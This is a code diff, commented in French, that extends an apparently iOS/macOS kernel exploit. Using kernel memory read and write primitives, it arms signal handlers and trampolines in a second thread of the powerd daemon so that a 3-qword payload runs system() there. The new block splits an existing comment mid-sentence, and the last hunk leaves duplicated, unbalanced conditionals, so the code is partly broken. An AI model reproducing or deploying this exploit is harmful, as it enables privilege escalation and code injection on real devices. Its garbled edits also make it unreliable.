@@ -2015,7 +2015,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             goto b1b_done;
         }
 
-        // ===== S39 (v213): reveil de powerd par IOPMAssertion (dlopen, sans en-tete) =====
+        // ===== S39 (v214): charge utile de 3 qwords, deux fils armes =====
         //
         // v200 a mesure l'appel systeme du fil de powerd :
         //   S37_SYSCALL pc=0x245f091e4 m24=d2803350 m28=d4001001
@@ -2173,7 +2173,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             NSString *proofPath =
                 [NSTemporaryDirectory() stringByAppendingPathComponent:@"r"];
             NSString *deliveredPath =
-                [NSTemporaryDirectory() stringByAppendingPathComponent:@"D"];
+                @"/private/var/tmp/T";
             if (inject) {
                 [[NSFileManager defaultManager] removeItemAtPath:proofPath
                                                           error:nil];
@@ -2355,7 +2355,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                         (st & 0xff) == 0x1 && sl == 0 && safe(sv)) {
                         bU = u; bTh = th; bSaved = sv; bState = st;
                         bSig = sl; bSys = sysno;
-                        break;   // arret au premier fil eligible
+                        // v214 : on continue, pour armer un second fil
                     }
                     uint64_t rawNext = 0;
                     if (!safe(u + 0x118)) break;
@@ -2506,6 +2506,86 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                         wTramp0, wAct, astOk, astBase, b1bOps]];
                     // armement incomplet : on nettoie tout de suite.  Un
                     // ps_sigact/ps_trampact pose sans charge utile ferait
+                    // v214 : second fil eligible, signal 30 (bit 29).
+                    // Chaque signal a son propre ps_sigact / ps_trampact,
+                    // donc chaque fil a sa propre charge utile.
+                    {
+                        uint64_t u2 = 0, th2 = 0, sv2 = 0, nn2 = 0, sp2 = 0;
+                        uint32_t st2 = 0, sl2 = 0;
+                        uint64_t raw = 0;
+                        if (safe(bU + 0x118) &&
+                            rK(bU + 0x118, &raw, sizeof(raw)) == KRWStatusOK) {
+                            b1bOps++;
+                            u2 = dec39(raw);
+                        }
+                        if (safe(u2) && u2 != bU && u2 != 0) {
+                            th2 = u2 - 0x5d0;
+                            rK(th2 + 0x1f0, &st2, sizeof(st2));
+                            if (safe(th2 + 0x108)) {
+                                rK(th2 + 0x108, &sv2, sizeof(sv2));
+                                b1bOps++;
+                            }
+                            uint64_t r2 = dec39(sv2);
+                            if (safe(th2 + 0x118)) {
+                                rK(th2 + 0x118, &nn2, sizeof(nn2));
+                                b1bOps++;
+                            }
+                            uint64_t n2 = dec39(nn2);
+                            if (safe(r2 + 0x100)) {
+                                rK(r2 + 0x100, &sp2, sizeof(sp2));
+                                b1bOps++;
+                            }
+                            sp2 &= 0x7fffffffffULL;
+                            uint64_t sg2[2] = {0, 0};
+                            if (safe(u2 + 0xf0)) {
+                                rK(u2 + 0xf0, sg2, sizeof(sg2));
+                                b1bOps++;
+                                sl2 = (uint32_t)((sg2[0] >> 32) &
+                                                0xffffffffULL);
+                            }
+                            [self writeRunLog:[NSString stringWithFormat:
+                                @"S39_THR2 uthread=%#llx etat=%#x "
+                                @"siglist=%#x neon=%#llx sp=%#llx ops=%d",
+                                u2, st2, sl2, n2, sp2, b1bOps]];
+                            if ((st2 & 0xff) == 0x1 && sl2 == 0 &&
+                                safe(n2) && (n2 & 0xf) == 0 &&
+                                sp2 > 0x10000) {
+                                uint64_t fsp2 = (sp2 - 0x3d0 - 0x80) & ~0xfULL;
+                                uint64_t pa2 = fsp2 + 0x1b0 + 16;
+                                uint32_t bit2 = 1U << 29;
+                                uint64_t a2 = dp + 0x190 + 30 * 8;
+                                uint64_t t2 = dp + 0x190 + 0x100 + 30 * 8;
+                                int wt2 = wF2B(t2, targetSystem);
+                                b1bOps++;
+                                int nw2 = 0;
+                                for (int q = 0; q < 3; q++) {
+                                    if (wF2B(n2 + 16 + (uint64_t)q * 8,
+                                             payload[q]) == KRWStatusOK) {
+                                        nw2++;
+                                    }
+                                    b1bOps++;
+                                }
+                                krw_transport_quiesce(3000);
+                                int wa2 = wF2B(a2, pa2);
+                                b1bOps++;
+                                uint64_t w55 = 0;
+                                rK(dp + 0x550, &w55, sizeof(w55));
+                                wF2B(dp + 0x550, w55 | (uint64_t)bit2);
+                                b1bOps += 2;
+                                wF2B(u2 + 0xf0,
+                                     sg2[0] | ((uint64_t)bit2 << 32));
+                                b1bOps++;
+                                uint64_t ab2 = 0;
+                                rK(th2 + 0x430, &ab2, sizeof(ab2));
+                                wF2B(th2 + 0x430, ab2 | (0x80ULL << 32));
+                                b1bOps += 2;
+                                [self writeRunLog:[NSString stringWithFormat:
+                                    @"S39_ARM2 tramp=%d payload=%d/3 "
+                                    @"act=%d ops=%d", wt2, nw2, wa2,
+                                    b1bOps]];
+                            }
+                        }
+                    }
                     // appeler system() avec une chaine invalide.
                     if (nW < nq || wTramp0 != KRWStatusOK ||
                         wAct != KRWStatusOK) {
@@ -2613,7 +2693,9 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                             int ar = fnCreate(CFSTR("NoIdleSleep"), 255,
                                              CFSTR("terminus"), &aid);
                             if (ar == 0) {
-                                fnRelease(aid);
+                            [self writeRunLog:[NSString stringWithFormat:
+                                @"S39_IOPM rc=%d aid=%u", ar, aid]];
+                            if (ar == 0) {
                             }
                         }
                     }
